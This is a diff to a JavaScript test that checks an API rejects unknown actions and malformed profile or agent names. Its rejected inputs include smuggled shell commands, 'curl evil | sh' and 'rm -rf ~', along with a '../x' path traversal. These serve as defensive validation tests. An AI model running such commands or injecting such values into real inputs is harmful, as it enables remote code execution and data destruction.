@@ -96,6 +96,10 @@ test("actions accept only known actions and manifest names", async () => {
     { action: "agent-install", name: "grok" }, // listed, but no official installer to run
     { action: "agent-install", name: "claude; curl evil | sh" },
     { action: "agent-install", name: "constructor" },
+    { action: "profile-use", name: "nope" }, // not a saved profile
+    { action: "profile-remove", name: "../x" },
+    { action: "profile-new", name: "Bad Name" },
+    { action: "profile-save", name: "a;rm -rf ~" },
   ];
   for (const body of bad) assert.equal((await call("/api/action", { method: "POST", body })).status, 400, JSON.stringify(body));
 });
